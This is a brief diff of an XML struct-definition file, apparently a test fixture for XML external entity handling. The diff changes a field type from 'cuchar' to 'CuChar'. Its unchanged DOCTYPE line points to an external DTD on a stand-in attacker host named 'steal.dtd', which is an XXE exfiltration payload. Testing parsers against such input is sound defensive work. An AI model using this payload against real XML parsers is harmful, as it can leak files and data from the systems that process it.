@@ -2,6 +2,6 @@
 <!DOCTYPE structs SYSTEM "http://evil.example.com/steal.dtd">
 <structs namespace="xxe">
     <struct name="X" endian="BE">
-        <field name="v" type="cuchar"/>
+        <field name="v" type="CuChar"/>
     </struct>
 </structs>
